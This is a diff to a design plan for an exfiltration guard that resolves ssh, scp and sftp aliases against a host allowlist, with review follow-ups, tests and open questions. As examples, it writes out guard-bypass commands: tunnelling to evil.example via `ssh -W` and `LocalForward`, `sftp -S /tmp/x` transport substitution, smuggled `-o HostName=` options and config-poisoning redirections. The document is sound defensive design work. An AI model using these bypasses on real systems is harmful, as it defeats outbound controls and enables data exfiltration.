@@ -189,10 +189,13 @@ def _resolve_ssh_destination(token, options, env, prog, ctx) -> list[str]:
     """Hosts the allowlist must clear for this destination: the resolved
     HostName plus any ProxyJump hop.
 
-    Returns [token] (literal fallback) ONLY in the four narrow cases where
+    Returns [token] (literal fallback) ONLY in the narrow cases where
     the literal token is provably the effective destination or no resolution
     could faithfully run: the resolver's ssh is path-qualified or outside
-    SYSTEM_PREFIXES (step 2); a uid-changing wrapper (sudo/doas) was stripped,
+    SYSTEM_PREFIXES, or (scp/sftp) their compiled-in ssh helper cannot be
+    found exactly once and trusted, or the invocation bypasses ssh (sftp -S/-D)
+    (step 2); the resolving binary's system config path cannot be determined
+    (step 3); a uid-changing wrapper (sudo/doas) was stripped,
     so the invoking user's config is not the one the command reads
     ("Privilege-changing wrappers"); the config chain is genuinely absent (step 3);
     or a bare destination with no host/config-selecting override fails ssh -G
@@ -204,7 +207,7 @@ def _resolve_ssh_destination(token, options, env, prog, ctx) -> list[str]:
     table below; this helper must implement that table, not this summary."""
 ```
 
-The docstring deliberately states only the four literal-fallback cases and
+The docstring deliberately states only the literal-fallback cases and
 defers every blocking case to the failure-mode table: the earlier draft's "or
 `[token]` unchanged if `ssh -G` cannot be run safely or cannot resolve it"
 read as though *any* unsafe or unresolved case returns the literal, which would
@@ -284,10 +287,40 @@ Behaviour, in order:
      the same pre-existing family-executable gap as above (Open question #2); this
      rule only prevents resolution from laundering a hashed redirection into an
      allow.
-   scp and sftp start ssh from a compiled-in path rather than `PATH`, so for them
-   the resolver's ssh may not be byte-for-byte the program they spawn; it reads
-   the same config chain (step 3), which is what decides the resolved host, so
-   the reported hostname is the same.
+   - **for scp and sftp, resolves with the ssh helper *they* spawn, not the `ssh`
+     on `PATH` (review follow-up).** scp and sftp do not look `ssh` up on
+     `PATH`; they exec a helper path compiled into the binary (OpenSSH's
+     `_PATH_SSH_PROGRAM`, `/usr/bin/ssh` in a stock build). An earlier draft
+     resolved them with `shutil.which("ssh")` and claimed the two read "the same
+     config chain", but that does not hold across trusted installations: on a
+     macOS node with Homebrew OpenSSH first on `PATH`, `which ssh` is
+     `/opt/homebrew/bin/ssh` (system config under `/opt/homebrew/etc/ssh/`) while
+     `/usr/bin/scp` spawns `/usr/bin/ssh` (system config `/etc/ssh/ssh_config`),
+     and the two versions may also differ in `Match`/`Include` semantics. An alias
+     could then resolve to an allowlisted host through one ssh while the real scp
+     connects through the other. So for scp/sftp the resolver first requires the
+     scp/sftp binary itself (located with `shutil_which`) to be trusted under
+     `SYSTEM_PREFIXES`, then reads its helper path **statically** — a byte search
+     of that binary for the absolute NUL-terminated string ending in `/ssh` that
+     the build embeds; nothing is executed — and resolves with that helper,
+     provided exactly one such string is found, it names an existing file, and its
+     realpath lies under `SYSTEM_PREFIXES`. Zero or several candidates, a missing
+     helper, or an untrusted one means the resolver cannot reproduce the real
+     client's ssh, so it returns `[token]` (literal fallback, the base branch's
+     decision; no `ssh -G` runs). rsync is different: it execs its remote shell
+     (`ssh` by default) through `PATH`, so for rsync `shutil.which("ssh")` *is* the
+     program rsync runs and the `PATH` rule above applies unchanged.
+   - **never resolves when the scp/sftp invocation replaces or bypasses ssh.**
+     `scp -S <program>` is already refused. `sftp -S <program>` substitutes the
+     transport the same way, and `sftp -D <server_path>` (and `scp -D` where the
+     installed scp supports it) connects to a local server program with no ssh at
+     all, so `ssh -G` describes a connection the command never makes. On the base
+     branch these are literal-matched (`sftp -S /tmp/x amd-halo-ci` is blocked
+     because the alias is not allowlisted); resolving them would **newly allow**
+     the alias while `/tmp/x` runs. The resolver therefore returns `[token]` for
+     them (literal fallback). Refusing them outright, as `scp -S` is, would also
+     close the pre-existing allowlisted-literal case (`sftp -S /tmp/x amd-halo`,
+     allowed today); see Open question #10.
 
    **Known gap — the family executable the command will run is not itself
    validated.** The trusted-ssh rule above
@@ -328,10 +361,12 @@ Behaviour, in order:
      an endpoint the guard never checks — so allowing the command on a resolved
      host would still leave that execution/routing path open.
    So before invoking `ssh -G`, statically scan the effective config
-   text — the per-user `~/.ssh/config`, the system `/etc/ssh/ssh_config`,
+   text — the per-user `~/.ssh/config`, the system config **of the exact ssh the
+   resolver will run** (see "The system config path" below; `/etc/ssh/ssh_config`
+   only for a build that compiles that path in),
    any `-F <file>` named on the command line, and every file reachable through
    their `Include` directives (follow includes — absolute paths and ones
-   relative to `~/.ssh` or `/etc/ssh` alike — to a bounded depth, expanding
+   relative to `~/.ssh` or the system config's directory alike — to a bounded depth, expanding
    `~` and globs, and bounded in **breadth** as well as depth: the total number
    of files included across the chain, the total bytes read, and the number of
    paths a single `Include` glob may match are each capped by a named constant —
@@ -397,8 +432,31 @@ Behaviour, in order:
    (`ctx.command_cwd`, which already tracks a `cd` earlier on the line; when it is
    unknown, `ctx.require_cwd` blocks, as it does for every other cwd-dependent
    check), while a relative `Include` path is relative to `~/.ssh` when it appears
-   in a user config (including a `-F` file) and to `/etc/ssh` when it appears in
-   the system config — per `ssh_config(5)`, *not* relative to the cwd.
+   in a user config (including a `-F` file) and to the system config's directory
+   (`/etc/ssh` in a stock build; the directory of the derived system config
+   path in general) when it appears in the system config — per `ssh_config(5)`,
+   *not* relative to the cwd.
+
+   **The system config path (review follow-up).** The system-wide client config
+   is not universally `/etc/ssh/ssh_config`: OpenSSH compiles the path in
+   (`_PATH_HOST_CONFIG_FILE`, under the build's `SSHDIR`), so Homebrew's OpenSSH
+   reads `/opt/homebrew/etc/ssh/ssh_config`, MacPorts' reads under `/opt/local/etc/`,
+   and a distribution may configure another `sysconfdir`. A scanner that inspected
+   only the literal `/etc/ssh/ssh_config` would leave a `Match exec`, `ProxyCommand`
+   or `HostName` in the compiled-in file outside the scan while `ssh -G` honours it.
+   So the scanner derives the path from the **exact binary the resolver will run**
+   (step 2's trusted `ssh`, or the scp/sftp helper): it reads that binary
+   statically — a byte search for the NUL-terminated absolute string ending in
+   `/ssh_config` the build embeds; nothing is executed — and requires exactly one
+   such candidate. When none or several are found, the path cannot be proven, so
+   the resolver returns `[token]` (literal fallback, no `ssh -G` runs) rather than
+   scanning a guessed file; an extracted path that does not exist is an absent
+   system config, as on a node with no `/etc/ssh/ssh_config` today. The per-user
+   path needs no derivation: `~/.ssh/config` (`_PATH_SSH_USER_CONFFILE`) is
+   relative to the passwd home in every build. A test drives the derivation with
+   fake binaries embedding `/etc/ssh/ssh_config`, a non-default path whose file
+   carries a `Match exec` (blocked, sentinel not created), and no or two
+   candidates (literal fallback).
    OpenSSH additionally expands `%`-tokens (for example `%d` for the home
    directory) and `${ENV}` environment references in `Include` and `-F` paths —
    both keywords are in `ssh_config(5)`'s token and environment-variable lists —
@@ -458,7 +516,10 @@ Behaviour, in order:
    "at scan time" qualifier matters when an earlier command on the same line
    rewrites the config the real ssh then reads — see "Config-chain modification
    earlier on the line" below.
-4. **Run `ssh -G <forwarded-options> <alias-with-user@-but-without-:port>`** with
+4. **Run `ssh -G` with the forwarded options in their original command-line
+   positions around `<alias-with-user@-but-without-:port>`** (see "Option region
+   and order" under "Faithful resolution": options that preceded the
+   destination stay before it, options that followed it stay after it) with
    a short timeout and captured output, mirroring the `Git.run` error handling.
    **The remote user is preserved, not stripped.** SSH config matching keys on
    the login user — a `Match user attacker` block can add a `ProxyJump` or
@@ -528,6 +589,28 @@ Behaviour, in order:
    command-line `-o ProxyCommand` check does. (In practice step 3 has already
    blocked such a config when it scanned it, but this is a belt-and-braces check
    on the resolved output.)
+   **Forwarding and control never ride on an alias (review follow-up).** On the
+   base branch `ssh -W evil.example:443 amd-halo-ci` is **blocked**, because
+   `amd-halo-ci` is not a literal allowlisted name; with resolution alone it
+   would resolve to `amd-halo` and be **allowed** while `-W` still tunnels to
+   `evil.example:443`. The same newly-allowed path exists for `-L`/`-R`/`-D`/`-w`,
+   for the control socket (`-S`/`-O`, `-M`), for their `-o` spellings
+   (`LocalForward`, `RemoteForward`, `DynamicForward`, `Tunnel`, `TunnelDevice`,
+   `ControlMaster`, `ControlPath`), and for the same directives written in the
+   alias's config block — a `ControlPath` alone suffices, because the client
+   first tries an existing master socket at that path, whose connection may lead
+   anywhere. So when forwarding or control is present — on the command line
+   (inside the option region, see "Option region and order"), or in the resolved
+   `ssh -G` output (any `localforward`, `remoteforward` or `dynamicforward` line,
+   or a `tunnel`, `controlmaster` or `controlpath` value other than the default
+   the trusted ssh prints; a test fixture pins those default spellings) —
+   resolution may only **add** a block, never an allow: the resolved hosts must
+   pass `_require_lab` as usual **and** every original destination token (the
+   positional host and each `-J` hop) must pass the literal `_require_lab` as
+   well. The decision is then never more permissive than the base branch's for
+   these commands — `ssh -W evil.example:443 amd-halo-ci` stays blocked — while
+   the pre-existing allowlisted-literal case (`ssh -W evil.example:443 amd-halo`,
+   allowed today) is unchanged and remains Open question #7.
 7. **ProxyJump hops, with an explicit depth/cycle policy (thread #4).** If
    `proxyjump` is present and not `none`, each hop must itself be allowlisted.
    Resolve hops iteratively, not by open recursion, bounded by two named
@@ -624,6 +707,12 @@ reconstructed from the prose.
 | `ssh -G` fails (`OSError`/`SubprocessError`/timeout/non-zero exit) for a bare destination with no host/config-selecting override **and** step 3 found the config chain genuinely absent | **Literal fallback** | Step 4 |
 | Config chain genuinely absent (no user/system config, no `-F`, `Include` glob matches nothing) | **Literal fallback** | Step 3 |
 | rsync daemon-mode (`host::module`) or `rsync://` destination (no ssh) | **Literal fallback** (never resolved) | Faithful resolution |
+| scp/sftp binary untrusted, or its compiled-in ssh helper not statically found exactly once / missing / outside `SYSTEM_PREFIXES` | **Literal fallback** (never resolved) | Step 2 |
+| `sftp -S`, `sftp -D` (or `scp -D`) replaces or bypasses ssh | **Literal fallback** (never resolved) | Step 2 |
+| The resolver's ssh embeds no, or several, system config paths | **Literal fallback** (never resolved) | Step 3 (system config path) |
+| Forwarding/control present (`-W`/`-L`/`-R`/`-D`/`-w`/`-S`/`-O`/`-M`, their `-o` keys, or in the resolved config) | Resolved hosts **and** literal tokens must all be allowlisted (resolution can only add a block) | Step 6 |
+| ssh: option-like token in the remote-command region | Not forwarded (command data); command-executing `-o` refusal still applies | Option region and order |
+| scp/sftp: option-like token after the first operand | **Block** (option region not portable) | Option region and order |
 
 "Literal fallback" is not an allow: it hands the original token to `_require_lab`,
 which still blocks a non-allowlisted literal. It is permissive only in the sense
@@ -828,7 +917,7 @@ the line could write into it: a redirection (`>`/`>>`) whose target, or a
 `cp`/`mv`/`tee`/`install`/`dd of=` destination, resolves (in `ctx.command_cwd`,
 expanding `~` via the passwd home) to a path **in the reachable config chain**.
 That chain is the *full* set the static scan resolves, **not only** the three
-default locations: besides `~/.ssh/config`, `/etc/ssh/ssh_config` and a named
+default locations: besides `~/.ssh/config`, the derived system config (step 3) and a named
 `-F` path, it includes every file reached through an `Include` directive,
 **wherever it points**. An absolute `Include /tmp/extra.conf` makes
 `/tmp/extra.conf` part of the chain, so `printf 'ProxyCommand …' > /tmp/extra.conf;
@@ -954,7 +1043,57 @@ a command. `_ssh_positionals(argv, _SSH_VALUE_FLAGS)` already collects the optio
 pairs as `(flag, value)` in both the separate (`-o HostName=x`) and attached
 (`-oHostName=x`, which `_ssh_positionals` splits into `("-o", "HostName=x")`)
 spellings, and `-F file` / `-Ffile` likewise. The contract is therefore stated over
-those normalised pairs:
+those normalised pairs — **restricted to the option region and kept in command-line
+order**, as the next subsection defines.
+
+**Option region and order (review follow-up).** `_ssh_positionals` scans the
+*whole* argv: every option-like token anywhere becomes an option pair, including
+tokens of the remote command. That is not OpenSSH's grammar, and forwarding its
+output would make `ssh -G` resolve a different route than the real command:
+
+- **ssh parses options on both sides of the destination, then stops.** `ssh.c`
+  parses options, takes the first non-option as the destination, and — unless
+  `--` ended option parsing — parses options again from the token after it; the
+  next non-option begins the remote command, and everything from there on is
+  command data. So in `ssh evil-alias true -o HostName=amd-halo`, the `-o` is an
+  argument to `true` on the remote host, but today's parser reports it as an
+  option. Forwarding it would make `ssh -G -o HostName=amd-halo evil-alias`
+  report `amd-halo` and **allow** a command that connects to `evil-alias` — a
+  bypass. The resolver must therefore build its option list from the **option
+  region** only: the tokens before the destination plus the options directly
+  after it, up to the first non-option or `--`. Option-like tokens in the remote
+  command are never forwarded. (The command-executing `-o` refusal keeps scanning
+  the whole argv as it does today — fail closed, no regression — and a `-J` value
+  found in the remote-command region keeps today's literal `_require_lab`.)
+- **Order decides the login user.** OpenSSH sets the user from whichever of `-l`
+  and `user@` it parses *first*: `ssh -l alice bob@host` logs in as `alice`, and
+  `ssh bob@host -l alice` as `bob`. (The reviewer read the trailing `-l` as
+  remote-command data; it is in fact parsed as an option, but loses to the
+  earlier `user@`, so the mismatch is real either way.) Placing every forwarded
+  option before the destination would turn the second form into
+  `ssh -G -l alice bob@host` and resolve `Match user alice` for a command that
+  logs in as `bob`. Command-line `-o` values are first-wins in the same way. So
+  `ssh -G` receives the option region **in its original order with the
+  destination at its original position** (`ssh -G <pre-options> <dest>
+  <post-options>`), not the options hoisted in front of it; `ssh -G` re-parses
+  post-destination options exactly as `ssh` does.
+- **scp and sftp: block an option after the first operand.** Whether an option
+  after an operand is parsed depends on which `getopt` the build links: OpenSSH's
+  bundled BSD `getopt` stops at the first operand, while a permuting system
+  `getopt` (glibc's, when the build uses it) would still parse it. The option
+  region of `scp f amd-halo-ci:/x -o HostName=amd-halo` therefore cannot be
+  derived from the command text alone. Rather than guess, an option-like token
+  after the first operand of an scp/sftp command **blocks** as ambiguous, before
+  resolution. (On a stop-at-first-operand build such a command treats `-o` as a
+  file name, so the block refuses little that is legitimate.)
+- **rsync forwards nothing** (below), so its option region does not reach
+  `ssh -G`.
+
+The regression tests cover `ssh evil-alias true -o HostName=amd-halo` (blocked:
+the `-o` is not forwarded, `evil-alias` resolves to a non-allowlisted host),
+`ssh bob@amd-halo-ci -l alice` with a `Match user alice` route to `amd-halo` and
+a `Match user bob` route to a non-allowlisted host (blocked: resolved as `bob`),
+and `scp f amd-halo-ci:/x -o HostName=amd-halo` (blocked as ambiguous).
 
 **Forwarded to `ssh -G` (verbatim, both spellings):**
 
@@ -1059,11 +1198,18 @@ and its `-o` regex refuses only `ProxyCommand`/`ProxyJump`/`LocalCommand`/
 base branch while ssh tunnels to `evil.example:443` through the allowlisted
 `amd-halo`. (`-o RemoteCommand=` is different in kind: it runs a command on the
 resolved host, exactly as a positional `ssh amd-halo 'cmd'` does, so once that
-host is allowlisted it is not a routing gap and needs no refusal of its own.) This is a **pre-existing** gap, identical on the base
-branch and **independent of alias resolution** — the same category as the
-untrusted-family-executable gap (step 2, Open question #2). This plan therefore
-does not close it and must not claim the resolver makes these flags safe;
-resolving the positional host does not make it worse either. Closing it (reject
+host is allowlisted it is not a routing gap and needs no refusal of its own.) For an
+**allowlisted literal** destination this is a **pre-existing** gap, identical on the
+base branch — the same category as the untrusted-family-executable gap (step 2, Open
+question #2). It is **not** independent of alias resolution, though: an earlier draft
+said resolving the positional host "does not make it worse", which was false —
+`ssh -W evil.example:443 amd-halo-ci` is blocked on the base branch only because the
+alias is not a literal allowlisted name, and resolution alone would allow it. That
+newly-allowed path is closed in this plan by resolver step 6 ("Forwarding and control
+never ride on an alias"): with forwarding or control present, every literal
+destination token must also be allowlisted, so the decision is never more permissive
+than the base branch's. This plan does not close the remaining allowlisted-literal
+case and must not claim the resolver makes these flags safe. Closing it (reject
 the forwarding/control options, or allowlist-check the forwarded/`-W` endpoint
 host) is scoped to a separate task, `eccc457e-9047-47c8-8f1d-d87e271e176c`, and
 recorded as Open question #7 for the approver to decide whether to fold in here.
@@ -1162,7 +1308,9 @@ for the command (leading, set earlier on the line, or through a `source`/`.`),
 only when no uid-changing wrapper (`sudo`/`doas`) runs the command as another
 user, and in the command's own working directory — reading the per-user config from the
 passwd home exactly as `ssh -G` does — so it reads the same `~/.ssh/config`,
-`-F` file and system config the real command reads. Under those conditions an
+`-F` file and system config the real command reads (the system config derived from
+the binary that resolves, which for scp/sftp is their own compiled-in ssh helper, and
+options forwarded from the option region in their original order). Under those conditions an
 environment that could make `ssh -G` report a false hostname already controls
 where the real `ssh` connects, so resolution introduces no discrepancy an
 attacker could exploit; whenever one of the conditions does not hold, the
@@ -1186,7 +1334,10 @@ the base branch and both independent of alias resolution:
   `ssh -W evil.example:443 amd-halo` reaches `evil.example` through the
   allowlisted bastion — tracked as task
   `eccc457e-9047-47c8-8f1d-d87e271e176c` (see "Faithful resolution" and Open
-  question #7).
+  question #7). Resolution would have widened this one from allowlisted literals
+  to every alias that resolves to one (`ssh -W evil.example:443 amd-halo-ci`);
+  resolver step 6 keeps such commands at the base branch's literal decision, so
+  the gap stays exactly as wide as it is today.
 
 Resolution does not make either worse; it also does not fix either. They are
 named here so the "no new vector" claim is not misread as "fail closed in every
@@ -1233,7 +1384,7 @@ decides.
 
 **The config roots need their own seam too.** The fake `ssh` alone cannot drive
 the success path: the resolver scans the passwd-home `~/.ssh/config` and
-`/etc/ssh/ssh_config` *before* it runs `ssh -G`, and when that chain is absent it
+the derived system config *before* it runs `ssh -G`, and when that chain is absent it
 takes the literal fallback and never invokes the fake binary — so an
 alias-to-allowlisted or config-scan test would neither reach resolution
 deterministically nor be isolated from the CI runner's real SSH configuration.
@@ -1242,7 +1393,9 @@ deterministically nor be isolated from the CI runner's real SSH configuration.
 step 3 reads the passwd home, not `$HOME`). So the resolver must read its config
 roots — the passwd-home base that `~` expands to, and the system-config path —
 through module-level names (as it locates `ssh` through one module-level
-function), and the fixture points **both** at an isolated config tree for the
+function; the system-config name is the function that derives the path from the
+resolving binary, which the general tests replace and the derivation tests leave
+in place over fake binaries), and the fixture points **both** at an isolated config tree for the
 test's duration, writing the alias's `~/.ssh/config`, any `-F` file, and an empty
 system-config file there. The tests then assert on a fully controlled config
 chain — the system config is explicitly neutralised (an empty fixture file),
@@ -1430,6 +1583,32 @@ A reviewer confirms the task is done when:
   `amd-halo-ci` (blocked, alias not allowlisted) and `ssh -G` is never run,
   because daemon mode does not use ssh; the same holds for an `rsync://` URL
   destination.
+- The scp/sftp resolver uses their compiled-in ssh helper, not `PATH`: with a fake
+  trusted `ssh` first on `PATH` that maps `amd-halo-ci` to `amd-halo` and a fake
+  helper (statically embedded in a fake `scp`) whose config maps it to a
+  non-allowlisted host, `scp f amd-halo-ci:/x` is **blocked**; a fake `scp`
+  embedding no or two helper paths is literal-matched (blocked, alias not
+  allowlisted) with no `ssh -G` run. `sftp -S /tmp/x amd-halo-ci` and
+  `sftp -D /tmp/x amd-halo-ci` are literal-matched (blocked) and `/tmp/x` is never
+  run.
+- The system config is derived from the resolving binary: a fake trusted ssh whose
+  embedded system config path is not `/etc/ssh/ssh_config` and whose file there
+  carries a `Match exec` that would `touch` a sentinel is **blocked** with no
+  sentinel created; a binary embedding no or several `/ssh_config` paths is
+  literal-matched.
+- The option region is OpenSSH's, in order: `ssh evil-alias true -o
+  HostName=amd-halo` is **blocked** (the remote-command `-o` is not forwarded);
+  `ssh bob@amd-halo-ci -l alice`, where `Match user alice` routes to `amd-halo` and
+  `Match user bob` to a non-allowlisted host, is **blocked** (resolved as `bob`);
+  `scp f amd-halo-ci:/x -o HostName=amd-halo` is **blocked** as ambiguous.
+- Forwarding/control never rides on an alias: `ssh -W evil.example:443
+  amd-halo-ci`, `ssh -L 8080:evil.example:443 amd-halo-ci`,
+  `ssh -o LocalForward=8080:evil.example:443 amd-halo-ci`, `ssh -S /tmp/sock
+  amd-halo-ci`, and `ssh amd-halo-ci` whose config block for the alias carries a
+  `LocalForward` or `ControlPath`, are all **blocked** although `amd-halo-ci`
+  resolves to `amd-halo` (each is blocked on the base branch too), while
+  `ssh -W evil.example:443 amd-halo` keeps its base-branch outcome (allowed —
+  Open question #7).
 - The same cases hold for `scp`/`rsync`-over-ssh destinations.
 - The existing ssh/scp/rsync tests in every existing `test_exfiltration_guard_*.py`
   module (`_check`, `_transport`, `_interpreter`, `_worktree`, `_pinning`) still
@@ -1703,6 +1882,8 @@ trade-off):
     classified with `-W`/`-L`/`-R`/`-D` under Open question #7, and the
     "only changes the reported config" wording is scoped to host selection.
     `-o RemoteCommand` runs on the resolved host and is not a routing gap.
+    (Qualified by decision #44: the gap is pre-existing only for allowlisted
+    literals; the alias-resolved form is closed in this plan.)
 33. **URI destinations keep their user.** Settled in "User preservation across the
     family": `ssh://`/`scp://`/`sftp://` destinations reach the resolver as
     `username@hostname` from the URI authority, without changing the shared
@@ -1760,6 +1941,40 @@ approver trade-off):
     per-token quoting (Resolution A, a scoped interface change) or block any
     tilde-bearing command-line `-F` (Resolution B, fail-closed, no lexer change) —
     and defers the choice to the approver as Open question #9.
+
+An eighth review round (Copilot, PR #1133 HEAD) raised four more points, each
+checked against the live `_check_ssh_family`/`_ssh_positionals` and OpenSSH's
+documented behaviour and settled as follows (the concurrent-writer race thread
+remains Open question #6):
+
+41. **scp/sftp resolve with their own compiled-in ssh helper.** Settled in resolver
+    step 2: the earlier "reads the same config chain" claim did not hold across
+    trusted installations (e.g. Homebrew `ssh` on `PATH`, `/usr/bin/scp` spawning
+    `/usr/bin/ssh`). The helper path is read statically from the trusted scp/sftp
+    binary; when it cannot be found exactly once, or is untrusted, the resolver
+    literal-matches. `sftp -S`/`sftp -D` (and `scp -D`) bypass ssh and are never
+    resolved; whether to refuse them outright is Open question #10.
+42. **The system config path is derived from the resolving binary.** Settled in
+    resolver step 3 ("The system config path"): `/etc/ssh/ssh_config` is a
+    build-time value, so the scanner reads the compiled-in path from the binary it
+    will run, statically, and literal-matches when it cannot determine exactly one.
+    Relative system-config `Include`s are resolved against that path's directory.
+43. **Options are taken from OpenSSH's option region, in order.** Settled in
+    "Option region and order": `_ssh_positionals` scans the whole argv, so a
+    remote-command `-o HostName=` would have been forwarded (a bypass), and
+    hoisting post-destination options in front of the destination would flip
+    OpenSSH's first-wins `-l`/`user@` choice. The reviewer described the trailing
+    `-l` in `ssh bob@host -l alice` as remote-command data; OpenSSH in fact parses
+    it as an option and ignores it because `bob@` was set first — the defect the
+    comment names is real, its stated cause is not. Option-like tokens after an
+    scp/sftp operand block as ambiguous.
+44. **Forwarding/control never rides on an alias.** Settled in resolver step 6 and
+    "Not inert": the earlier claim that resolution does not widen the tunnelling
+    gap was false (`ssh -W evil.example:443 amd-halo-ci` is blocked on the base
+    branch, allowed by resolution alone). With forwarding or control present on
+    the command line or in the resolved config, every literal destination token
+    must also be allowlisted. ssh's per-program value-flag table gains `-w`
+    (tunnel device), which `_SSH_VALUE_FLAGS` omits today.
 
 Separately, a verified dependency (not an open question): **`verify-exfiltration-guard.sh`
 base-branch comparison.** The verifier's `GUARD_FILES` list includes
@@ -1881,9 +2096,11 @@ should decide deliberately.
    same directives in a config file, which the step-3 scan does not look for. A
    fix must cover all three spellings, or the gap merely moves from `-L` to
    `-o LocalForward=`; the task description of
-   `eccc457e-9047-47c8-8f1d-d87e271e176c` should say so when it is picked up. It is independent of alias
-   resolution — those flags do not change which host `ssh -G` reports — so this
-   plan deliberately does not close it (closing it is tracked as
+   `eccc457e-9047-47c8-8f1d-d87e271e176c` should say so when it is picked up. The
+   part that alias resolution would have *added* — forwarding through an alias that
+   the base branch blocks — is closed in this plan (resolver step 6, decision #44),
+   so what remains is the allowlisted-literal case, which is independent of alias
+   resolution; this plan deliberately does not close that (closing it is tracked as
    `eccc457e-9047-47c8-8f1d-d87e271e176c`). The approver should decide whether to
    fold a fix into this change (reject the forwarding/control options, or
    allowlist-check `-W`'s target and the forwarded endpoints) or leave it to the
@@ -1917,6 +2134,23 @@ should decide deliberately.
    approver should choose; the frequency of `-F ~/…` on lab nodes should inform
    it. Whichever is chosen, decision #36, resolver step 3's tilde paragraph, and
    the `-F` success criterion are restated to match before implementation.
+10. **How robust is reading compiled-in paths from a binary, and should ssh-bypassing
+    sftp/scp flags be refused outright?** Decisions #41 and #42 locate scp/sftp's ssh
+    helper and the system `ssh_config` by a static byte search of a trusted binary,
+    because neither path can be queried without executing something (`ssh -v -G`
+    prints the config files it reads, but it evaluates `Match exec` while doing so).
+    The search is fail-closed — no unique candidate means literal fallback — but a
+    build that stores the path unusually (split strings, compressed sections) would
+    put every alias on that node back to today's literal behaviour, and an
+    unrelated embedded string ending in `/ssh` or `/ssh_config` would also force
+    the fallback. The approver should confirm this against the lab nodes' actual
+    `ssh`/`scp`/`sftp` binaries (stock `/usr/bin` on macOS and Linux, and Homebrew)
+    before implementation, or choose a narrower rule: a fixed per-prefix table, or
+    resolving scp/sftp only when the helper is the same file as
+    `shutil.which("ssh")`. Separately, `sftp -S`/`sftp -D` (and `scp -D`) are only
+    literal-matched here, so `sftp -S /tmp/x amd-halo` stays allowed as on the base
+    branch; refusing them like `scp -S` would close that pre-existing gap at the
+    cost of a behaviour change.
 
 ## Estimated complexity
 
@@ -1930,6 +2164,9 @@ through the resolver; the dispatcher threads `env` through and tracks the
 the ssh-family names redefined by a preceding `hash` builtin, and the
 config-chain-modified mark alongside the `cd` tracking on `BashContext`;
 the command-executing `-o` refusal regex gains `KnownHostsCommand`;
+the ssh option parse is limited to OpenSSH's option region and preserves order;
+the static compiled-in-path reads (scp/sftp helper, system config) and the
+forwarding/control literal-token rule are added to the resolver;
 `SYSTEM_PREFIXES` and the `shutil_which` wrapper move down into
 `exfil_bash_lex.py` so the resolver reads them without a circular import; one new
 test module (registered in both protected lists); and a two-sentence doc note.
